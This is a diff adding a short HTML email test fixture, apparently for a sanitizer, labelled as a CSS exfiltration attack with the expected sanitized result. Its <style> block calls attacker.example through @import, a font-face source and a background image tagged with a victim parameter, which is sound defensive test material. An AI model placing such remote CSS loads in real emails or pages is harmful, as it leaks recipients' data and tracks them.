@@ -1,0 +1,16 @@
+X-Velo-Attack: CSS exfiltration through a <style> block (@import, url())
+X-Velo-Safe: no @import, no remote url(); the <style> body carries no "<" and no remote URL survives except through the resolver
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head>
+<style>
+@import url("http://attacker.example/exfil.css");
+@font-face { font-family: leak; src: url("http://attacker.example/leak.woff"); }
+body { background-image: url("http://attacker.example/pixel.gif?u=victim"); }
+a { color: #036; }
+</style>
+</head><body>
+<p>Harmless visible text.</p>
+<a href="http://example.com/page">A kept navigation link</a>
+</body></html>
